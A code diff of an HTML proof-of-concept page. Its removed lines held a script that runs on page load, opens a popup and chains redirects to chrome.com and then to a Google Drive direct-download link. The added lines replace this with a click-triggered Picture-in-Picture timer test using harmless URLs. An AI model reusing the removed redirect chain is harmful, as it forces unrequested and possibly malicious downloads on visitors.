@@ -1,67 +1,343 @@
+
 <!DOCTYPE html>
 <html lang="id">
 <head>
-  <meta charset="UTF-8">
-  <title>Redirect Timing PoC</title>
-  <script>
-    const CONFIG = {
-      initialDelayMs: 3000,
-      stepDelayMs: 2000,
-      urls: [
-        "https://chrome.com",
-        "https://drive.usercontent.google.com/download?id=1rpMF3HMNrGGL47CQEkcVLzS674trhujL&export=download&authuser=0&confirm=t&uuid=733afb2e-0d6c-4da7-8ec5-883d0b792a34&at=AGN2oQ0VkjDRWTpZ7Vs-SmKiGHJ6:1773905849768"
-      ]
-    };
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Document PiP Timing PoC</title>
 
-    function isWindowUsable(win) {
-      return Boolean(win && !win.closed);
-    }
+<style>
+* {
+  box-sizing: border-box;
+}
 
-    function chainRedirect(win, urls, index = 0, stepDelayMs = 2000) {
-      if (!isWindowUsable(win)) {
-        console.warn("[!] Target window is unavailable or closed; stopping chain.");
-        return;
-      }
+body {
+  margin: 0;
+  padding: 30px;
+  background: #111827;
+  color: #f9fafb;
+  font-family: Arial, sans-serif;
+}
 
-      if (index >= urls.length) {
-        console.log("[+] Redirect chain completed.");
-        return;
-      }
+.container {
+  max-width: 700px;
+  margin: auto;
+}
 
-      const targetUrl = urls[index];
-      console.log(`[>] Step ${index + 1}/${urls.length} -> ${targetUrl}`);
+button {
+  padding: 12px 18px;
+  margin: 6px 4px 6px 0;
+  border: 0;
+  border-radius: 8px;
+  cursor: pointer;
+  background: #2563eb;
+  color: white;
+  font-size: 14px;
+}
 
-      try {
-        win.location.replace(targetUrl);
-      } catch (err) {
-        console.error("[!] Failed to replace location:", err);
-        return;
-      }
+button:disabled {
+  opacity: 0.5;
+  cursor: not-allowed;
+}
 
-      if (index + 1 < urls.length) {
-        setTimeout(() => {
-          chainRedirect(win, urls, index + 1, stepDelayMs);
-        }, stepDelayMs);
-      }
-    }
+#log {
+  margin-top: 20px;
+  padding: 15px;
+  background: #030712;
+  border-radius: 8px;
+  min-height: 150px;
+  white-space: pre-wrap;
+  overflow-wrap: anywhere;
+  font-family: monospace;
+  font-size: 13px;
+}
 
-    function startRedirect(triggerSource = "onload") {
-      console.log(`[*] startRedirect triggered via: ${triggerSource}`);
-      const win = window.open("", "_blank");
-
-      if (!isWindowUsable(win)) {
-        console.warn("[!] window.open returned null or closed (likely blocked by popup blocker).");
-        return;
-      }
-
-      setTimeout(() => {
-        chainRedirect(win, CONFIG.urls, 0, CONFIG.stepDelayMs);
-      }, CONFIG.initialDelayMs);
-    }
-  </script>
+.note {
+  color: #9ca3af;
+  line-height: 1.6;
+}
+</style>
 </head>
-<body onload="startRedirect('onload')">
-  <h3>WAIT</h3>
-  <button type="button" onclick="startRedirect('click')">Trigger With User Gesture</button>
+
+<body>
+<div class="container">
+  <h2>Document PiP Timing Test</h2>
+
+  <p class="note">
+    Controlled test for timer execution and event sequencing
+    while a Document Picture-in-Picture window is active.
+  </p>
+
+  <button id="start">Start PiP Test</button>
+  <button id="stop">Stop Test</button>
+
+  <div id="log">Ready.</div>
+</div>
+
+<script>
+"use strict";
+
+const CONFIG = {
+  initialDelayMs: 3000,
+  stepDelayMs: 2000,
+
+  // Use harmless test destinations.
+  urls: [
+    "https://example.com/",
+    "https://chrome.com/"
+  ]
+};
+
+let pipWindow = null;
+let timerIds = [];
+let testRunning = false;
+let currentIndex = 0;
+
+const mainLog = document.getElementById("log");
+const startButton = document.getElementById("start");
+const stopButton = document.getElementById("stop");
+
+function log(message) {
+  const timestamp = new Date().toLocaleTimeString();
+
+  mainLog.textContent +=
+    "\n[" + timestamp + "] " + message;
+}
+
+function clearTimers() {
+  for (const timerId of timerIds) {
+    clearTimeout(timerId);
+  }
+
+  timerIds = [];
+}
+
+function schedule(callback, delay) {
+  const timerId = setTimeout(callback, delay);
+  timerIds.push(timerId);
+}
+
+function isPiPAvailable() {
+  return "documentPictureInPicture" in window;
+}
+
+function createPiPInterface(doc) {
+  doc.title = "PiP Timing Test";
+
+  const style = doc.createElement("style");
+
+  style.textContent = `
+    body {
+      margin: 0;
+      padding: 16px;
+      background: #111827;
+      color: white;
+      font-family: Arial, sans-serif;
+    }
+
+    h3 {
+      margin-top: 0;
+    }
+
+    button {
+      padding: 10px;
+      margin: 4px 0;
+      width: 100%;
+      border: 0;
+      border-radius: 6px;
+      background: #2563eb;
+      color: white;
+      cursor: pointer;
+    }
+
+    #status {
+      padding: 12px;
+      background: #030712;
+      border-radius: 6px;
+      overflow-wrap: anywhere;
+    }
+
+    #events {
+      font-size: 12px;
+      color: #9ca3af;
+      overflow-wrap: anywhere;
+    }
+  `;
+
+  doc.head.appendChild(style);
+
+  const heading = doc.createElement("h3");
+  heading.textContent = "PiP Timing Test";
+
+  const status = doc.createElement("div");
+  status.id = "status";
+  status.textContent = "Waiting...";
+
+  const events = doc.createElement("pre");
+  events.id = "events";
+  events.textContent = "Events will appear here.";
+
+  const openButton = doc.createElement("button");
+  openButton.textContent = "Open Current URL";
+
+  const closeButton = doc.createElement("button");
+  closeButton.textContent = "Close PiP";
+
+  doc.body.append(
+    heading,
+    status,
+    openButton,
+    closeButton,
+    events
+  );
+
+  return {
+    status,
+    events,
+    openButton,
+    closeButton
+  };
+}
+
+function updatePiP(message) {
+  if (!pipWindow || pipWindow.closed) {
+    return;
+  }
+
+  const status = pipWindow.document.getElementById("status");
+  const events = pipWindow.document.getElementById("events");
+
+  if (status) {
+    status.textContent = message;
+  }
+
+  if (events) {
+    events.textContent +=
+      "\n" + new Date().toLocaleTimeString() + " - " + message;
+  }
+}
+
+async function startPiP() {
+  if (!isPiPAvailable()) {
+    log("Document PiP API is not supported in this browser.");
+    return;
+  }
+
+  if (testRunning) {
+    log("Test is already running.");
+    return;
+  }
+
+  try {
+    // Must be called directly from a user gesture.
+    pipWindow =
+      await window.documentPictureInPicture.requestWindow({
+        width: 320,
+        height: 400
+      });
+
+    createPiPInterface(pipWindow.document);
+
+    pipWindow.document
+      .getElementById("openButton");
+
+    const openButton =
+      pipWindow.document.querySelector("button");
+
+    const buttons =
+      pipWindow.document.querySelectorAll("button");
+
+    const openCurrentButton = buttons[0];
+    const closePiPButton = buttons[1];
+
+    openCurrentButton.addEventListener("click", () => {
+      if (
+        currentIndex >= 0 &&
+        currentIndex < CONFIG.urls.length
+      ) {
+        // Explicit user action; opens a normal tab.
+        window.open(
+          CONFIG.urls[currentIndex],
+          "_blank",
+          "noopener,noreferrer"
+        );
+
+        log("User opened: " + CONFIG.urls[currentIndex]);
+      }
+    });
+
+    closePiPButton.addEventListener("click", () => {
+      pipWindow.close();
+    });
+
+    pipWindow.addEventListener("pagehide", () => {
+      log("PiP window closed.");
+      stopTest();
+      pipWindow = null;
+    });
+
+    testRunning = true;
+    currentIndex = 0;
+
+    log("Document PiP opened.");
+    updatePiP("Initial delay: 3 seconds");
+
+    schedule(() => {
+      runStep(0);
+    }, CONFIG.initialDelayMs);
+
+  } catch (error) {
+    log("Failed to open PiP: " + error.message);
+  }
+}
+
+function runStep(index) {
+  if (!testRunning) {
+    return;
+  }
+
+  if (!pipWindow || pipWindow.closed) {
+    log("PiP window is unavailable.");
+    stopTest();
+    return;
+  }
+
+  if (index >= CONFIG.urls.length) {
+    updatePiP("Sequence completed.");
+    log("Sequence completed.");
+    testRunning = false;
+    return;
+  }
+
+  currentIndex = index;
+
+  const target = CONFIG.urls[index];
+
+  updatePiP(
+    "Step " + (index + 1) + "/" +
+    CONFIG.urls.length + "\n\n" + target
+  );
+
+  log("Step " + (index + 1) + ": " + target);
+
+  if (index + 1 < CONFIG.urls.length) {
+    schedule(() => {
+      runStep(index + 1);
+    }, CONFIG.stepDelayMs);
+  }
+}
+
+function stopTest() {
+  clearTimers();
+
+  testRunning = false;
+
+  log("Test stopped.");
+  updatePiP("Test stopped.");
+}
+
+startButton.addEventListener("click", startPiP);
+stopButton.addEventListener("click", stopTest);
+</script>
 </body>
 </html>
